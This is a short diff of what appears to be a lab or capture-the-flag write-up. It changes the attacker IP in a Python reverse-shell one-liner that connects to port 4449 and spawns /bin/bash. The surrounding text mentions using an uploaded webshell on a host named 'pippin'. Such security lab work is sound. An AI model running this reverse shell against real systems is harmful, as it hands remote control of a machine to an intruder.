@@ -27,5 +27,5 @@ After this we moved onto pippin and leveraging an uploaded webshell to connect i
 
 
 
-python3 -c "import sys, socket, os, pty;s=socket.socket(socket.AF_INET, socket.SOCK_STREAM);s.connect(('10.0.17.103',4449));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn('/bin/bash');"
+python3 -c "import sys, socket, os, pty;s=socket.socket(socket.AF_INET, socket.SOCK_STREAM);s.connect(('10.0.17.78',4449));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn('/bin/bash');"
 # Reflection
